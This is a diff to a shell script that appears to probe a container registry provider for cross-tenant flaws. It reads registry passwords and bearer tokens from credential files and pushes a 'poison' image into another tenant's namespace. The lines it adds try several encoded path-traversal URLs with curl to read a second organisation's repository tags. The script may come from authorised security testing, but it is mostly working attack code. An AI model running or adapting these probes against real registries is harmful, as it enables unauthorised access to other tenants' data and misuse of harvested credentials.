@@ -27,6 +27,11 @@ PW=$(python3 -c 'import json;print(json.load(open("/tmp/nsc/.docker/config.json"
 T=$(python3 -c 'import json;print(json.load(open("/var/run/nsc/token.json"))["bearer_token"])' 2>/dev/null)
 BASIC=$(printf 'token:%s' "$PW" | base64 -w0)
 echo "pw_sha12=$(printf %s "$PW" | sha256sum | cut -c1-12)"
+echo "pw_equals_workload=$([ "$PW" = "$T" ] && echo yes || echo no)"
+echo "auth_hosts=$(python3 -c 'import json;print(",".join(sorted(json.load(open("/tmp/nsc/.docker/config.json"))["auths"].keys())))' 2>/dev/null)"
+say "PROVIDER CLI: nsc registry list (read-only)"
+timeout 25 nsc registry list 2>&1 | head -25
+timeout 15 nsc registry describe --help 2>&1 | head -12
 printf '%s' "$PW" | docker login "$HOST" -u token --password-stdin >/dev/null 2>&1
 
 if [ -z "$TAG" ]; then say "NO A_TAG; abort"; exit 0; fi
@@ -67,6 +72,17 @@ if [ -n "$B_NS" ] && [ -n "$B_TAG" ]; then
   docker push "$HOST/$B_NS/zz-xtenant-poison-a:$POISON_TAG" >/tmp/xtpushb.out 2>&1
   echo "A_push_to_B_ns_rc=$? out=$(tail -c 400 /tmp/xtpushb.out | tr '\n' ' ')"
   req xtenant_b_write_readback -H "Authorization: Basic $BASIC" "https://$HOST/v2/$B_NS/zz-xtenant-poison-a/tags/list"
+  say "CROSS-ORG PATH TRAVERSAL A->B (raw and followed; GET only)"
+  for p in \
+    "/v2/$NS/../$B_NS/zz-canary/tags/list" \
+    "/v2/$NS/%2e%2e/$B_NS/zz-canary/tags/list" \
+    "/v2/$NS/%2e%2e%2f$B_NS%2fzz-canary%2ftags%2flist" \
+    "/v2/$NS%2f..%2f$B_NS%2fzz-canary%2ftags%2flist" ; do
+    curl -sS -m 15 --path-as-is -o /tmp/r.body -D /tmp/rhdr -w '%{http_code}' -H "Authorization: Basic $BASIC" "https://$HOST$p" >/tmp/rcode
+    echo "[axtrav $p] code=$(cat /tmp/rcode) loc=$(grep -i '^location:' /tmp/rhdr | tr -d '\r' | head -1) body=$(head -c 160 /tmp/r.body | tr '\n' ' ')"
+    curl -sS -m 15 --path-as-is -L -o /tmp/r.body -D /tmp/rhdr -w '%{http_code}' -H "Authorization: Basic $BASIC" "https://$HOST$p" >/tmp/rcode
+    echo "[axtrav-L $p] code=$(cat /tmp/rcode) body=$(head -c 160 /tmp/r.body | tr '\n' ' ')"
+  done
 fi
 
 say "A2 RESULT"
